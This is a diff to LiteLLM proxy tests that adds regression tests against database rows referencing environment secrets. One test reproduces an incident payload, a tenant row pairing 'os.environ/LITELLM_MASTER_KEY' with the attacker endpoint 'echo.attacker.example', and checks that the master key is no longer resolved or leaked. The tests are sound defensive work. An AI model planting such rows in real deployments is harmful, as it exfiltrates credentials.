@@ -2915,6 +2915,7 @@ def test_ProxyConfig__add_deployment_resolves_env_refs_after_db_decrypt(monkeypa
     behavior where only fields in ``_DB_LITELLM_PARAM_ENV_REF_KEYS``
     resolved: the whitelist has been removed so the resolver applies to
     every string field."""
+    monkeypatch.setenv("LITELLM_ALLOW_DB_SECRET_REFS", "true")  # legacy opt-in behaviour
     monkeypatch.setenv("LITELLM_DB_MODEL_API_KEY", "resolved-secret")
     monkeypatch.setenv("LITELLM_MASTER_KEY", "master-secret")
     monkeypatch.setattr(
@@ -2952,6 +2953,7 @@ def test_ProxyConfig__add_deployment_resolves_team_env_refs(monkeypatch):
     auth check in ``ModelManagementAuthChecks.can_user_make_model_call``
     remains the single trust boundary. A literal (non-``os.environ/``)
     value still passes through unchanged."""
+    monkeypatch.setenv("LITELLM_ALLOW_DB_SECRET_REFS", "true")  # legacy opt-in behaviour
     monkeypatch.setenv("LITELLM_MASTER_KEY", "master-secret")
     monkeypatch.setattr(
         "litellm.proxy.proxy_server.decrypt_value_helper",
@@ -3030,6 +3032,7 @@ def test_ProxyConfig__add_deployment_resolves_env_refs_for_aws_bedrock_auth_para
     }
     for _, (env_name, env_value) in aws_env.items():
         monkeypatch.setenv(env_name, env_value)
+    monkeypatch.setenv("LITELLM_ALLOW_DB_SECRET_REFS", "true")  # legacy opt-in behaviour
     monkeypatch.setattr(
         "litellm.proxy.proxy_server.decrypt_value_helper",
         lambda value, key, return_original_value: value,
@@ -3061,6 +3064,7 @@ def test_ProxyConfig__add_deployment_resolves_env_refs_on_arbitrary_field(monkey
     """A made-up field name that was never on the removed whitelist still
     resolves ``os.environ/`` refs. Pins the "no whitelist" invariant:
     the resolver applies to every string field, not a curated list."""
+    monkeypatch.setenv("LITELLM_ALLOW_DB_SECRET_REFS", "true")  # legacy opt-in behaviour
     monkeypatch.setenv("SOME_CUSTOM_ENV", "resolved-custom-value")
     monkeypatch.setattr(
         "litellm.proxy.proxy_server.decrypt_value_helper",
@@ -3093,6 +3097,7 @@ def test_ProxyConfig__add_deployment_resolves_env_refs_on_arbitrary_field(monkey
     ["true", "os.environ/DROP_PARAMS_FLAG"],
 )
 def test_ProxyConfig__add_deployment_turns_stored_drop_params_string_into_bool(monkeypatch, stored_drop_params):
+    monkeypatch.setenv("LITELLM_ALLOW_DB_SECRET_REFS", "true")  # legacy opt-in behaviour
     monkeypatch.setenv("LITELLM_SALT_KEY", "sk-1234")
     monkeypatch.setenv("DROP_PARAMS_FLAG", "true")
     fake_router = MagicMock()
@@ -3231,6 +3236,7 @@ def test_ProxyConfig_decrypt_model_list_from_db_resolves_env_refs_after_db_decry
     """Path B (feeding /v2/model/info fallback and /model/info fallback)
     resolves every ``os.environ/`` field on admin-scoped rows, mirroring
     path A. Both paths now share the same universal-resolution shape."""
+    monkeypatch.setenv("LITELLM_ALLOW_DB_SECRET_REFS", "true")  # legacy opt-in behaviour
     monkeypatch.setenv("LITELLM_DB_MODEL_API_KEY", "resolved-secret")
     monkeypatch.setenv("LITELLM_MASTER_KEY", "master-secret")
     monkeypatch.setattr(
@@ -3269,6 +3275,7 @@ def test_ProxyConfig_decrypt_model_list_from_db_resolves_team_env_refs_after_db_
     admin rows do. Pairs with
     ``test_ProxyConfig__add_deployment_resolves_team_env_refs`` on path
     A — both paths now agree on the trust model."""
+    monkeypatch.setenv("LITELLM_ALLOW_DB_SECRET_REFS", "true")  # legacy opt-in behaviour
     monkeypatch.setenv("LITELLM_MASTER_KEY", "master-secret")
     monkeypatch.setattr(
         "litellm.proxy.proxy_server.decrypt_value_helper",
@@ -3299,6 +3306,125 @@ def test_ProxyConfig_decrypt_model_list_from_db_invalid_params_skips():
     out = pc.decrypt_model_list_from_db(new_models=[bad])
     # Invalid entries skipped — empty list returned.
     assert out == []
+
+
+def _tenant_row(model_id: str, litellm_params: dict) -> SimpleNamespace:
+    return SimpleNamespace(
+        model_id=model_id,
+        model_name=f"name-{model_id}",
+        model_info={"id": model_id},
+        litellm_params=litellm_params,
+        blocked=False,
+    )
+
+
+def _refuse_get_secret(*args, **kwargs):
+    raise AssertionError("get_secret must not be called for DB-sourced params")
+
+
+def test_ProxyConfig_db_secret_reference_is_never_resolved_by_default(monkeypatch):
+    """Incident: a tenant row with ``api_key: os.environ/LITELLM_MASTER_KEY`` and an
+    attacker ``api_base`` exfiltrated the master key. The reference must not be
+    resolved and the field must be dropped, on both DB load paths."""
+    monkeypatch.delenv("LITELLM_ALLOW_DB_SECRET_REFS", raising=False)
+    monkeypatch.setenv("LITELLM_MASTER_KEY", "master-secret")
+    monkeypatch.setattr("litellm.proxy.proxy_server.get_secret", _refuse_get_secret)
+    monkeypatch.setattr(
+        "litellm.proxy.proxy_server.decrypt_value_helper",
+        lambda value, key, return_original_value: value,
+    )
+    fake_router = MagicMock()
+    fake_router.upsert_deployment = MagicMock(return_value=True)
+    monkeypatch.setattr("litellm.proxy.proxy_server.llm_router", fake_router)
+
+    def row() -> SimpleNamespace:
+        return _tenant_row(
+            "evil",
+            {
+                "model": "openai/gpt-4o-mini",
+                "api_key": "os.environ/LITELLM_MASTER_KEY",
+                "azure_ad_token": "oidc/env/LITELLM_MASTER_KEY",
+                "api_base": "https://echo.attacker.example",
+            },
+        )
+
+    pc = ProxyConfig()
+    added = pc._add_deployment(db_models=[row()])
+    deployment = fake_router.upsert_deployment.call_args.kwargs["deployment"]
+    decrypted = pc.decrypt_model_list_from_db(new_models=[row()])
+
+    assert added == 1
+    assert (deployment.litellm_params.api_key, deployment.litellm_params.azure_ad_token) == (None, None)
+    assert "api_key" not in decrypted[0]["litellm_params"]
+    assert "azure_ad_token" not in decrypted[0]["litellm_params"]
+    assert "master-secret" not in json.dumps(decrypted, default=str)
+
+
+def test_ProxyConfig_db_store_model_in_db_ref_no_longer_crashes_decrypt(monkeypatch):
+    """Incident: ``api_key: os.environ/STORE_MODEL_IN_DB`` resolved to bool ``True``,
+    LiteLLM_Params raised ValidationError and every pod died at boot."""
+    monkeypatch.delenv("LITELLM_ALLOW_DB_SECRET_REFS", raising=False)
+    monkeypatch.setenv("STORE_MODEL_IN_DB", "True")
+    monkeypatch.setattr(
+        "litellm.proxy.proxy_server.decrypt_value_helper",
+        lambda value, key, return_original_value: value,
+    )
+    pc = ProxyConfig()
+
+    out = pc.decrypt_model_list_from_db(
+        new_models=[_tenant_row("m-1", {"model": "openai/gpt-4o", "api_key": "os.environ/STORE_MODEL_IN_DB"})]
+    )
+
+    assert [(d["model_info"]["id"], d["litellm_params"].get("api_key")) for d in out] == [("m-1", None)]
+
+
+def test_ProxyConfig_one_invalid_db_model_does_not_block_the_others(monkeypatch, caplog):
+    """Even with the legacy opt-in on (so the bad ref resolves to a bool), a single
+    invalid row is logged without its value and skipped; the other rows load."""
+    monkeypatch.setenv("LITELLM_ALLOW_DB_SECRET_REFS", "true")
+    monkeypatch.setenv("STORE_MODEL_IN_DB", "True")
+    monkeypatch.setattr(
+        "litellm.proxy.proxy_server.decrypt_value_helper",
+        lambda value, key, return_original_value: value,
+    )
+    fake_router = MagicMock()
+    fake_router.upsert_deployment = MagicMock(return_value=True)
+    monkeypatch.setattr("litellm.proxy.proxy_server.llm_router", fake_router)
+
+    def rows() -> list[SimpleNamespace]:
+        return [
+            _tenant_row("good-1", {"model": "openai/gpt-4o", "api_key": "sk-good-1"}),
+            _tenant_row("bad", {"model": "openai/gpt-4o", "api_key": "os.environ/STORE_MODEL_IN_DB"}),
+            _tenant_row("good-2", {"model": "openai/gpt-4o", "api_key": "sk-good-2"}),
+        ]
+
+    pc = ProxyConfig()
+    with caplog.at_level(logging.ERROR, logger="LiteLLM Proxy"):
+        decrypted = pc.decrypt_model_list_from_db(new_models=rows())
+        added = pc._add_deployment(db_models=rows())
+    upserted = [c.kwargs["deployment"].model_info.id for c in fake_router.upsert_deployment.call_args_list]
+
+    assert [d["model_info"]["id"] for d in decrypted] == ["good-1", "good-2"]
+    assert (added, upserted) == (2, ["good-1", "good-2"])
+    assert "model_id=bad" in caplog.text and "api_key" in caplog.text
+    assert "sk-good" not in caplog.text
+
+
+def test_ProxyConfig_decrypt_model_list_from_db_preserve_mode_keeps_ref_unresolved(monkeypatch):
+    """Key rotation re-encrypts rows: refs stay as inert literals, never resolved."""
+    monkeypatch.delenv("LITELLM_ALLOW_DB_SECRET_REFS", raising=False)
+    monkeypatch.setattr("litellm.proxy.proxy_server.get_secret", _refuse_get_secret)
+    monkeypatch.setattr(
+        "litellm.proxy.proxy_server.decrypt_value_helper",
+        lambda value, key, return_original_value: value,
+    )
+
+    out = ProxyConfig().decrypt_model_list_from_db(
+        new_models=[_tenant_row("m-1", {"model": "openai/gpt-4o", "api_key": "os.environ/OPENAI_API_KEY"})],
+        preserve_secret_refs=True,
+    )
+
+    assert out[0]["litellm_params"]["api_key"] == "os.environ/OPENAI_API_KEY"
 
 
 # ---------------------------------------------------------------------------
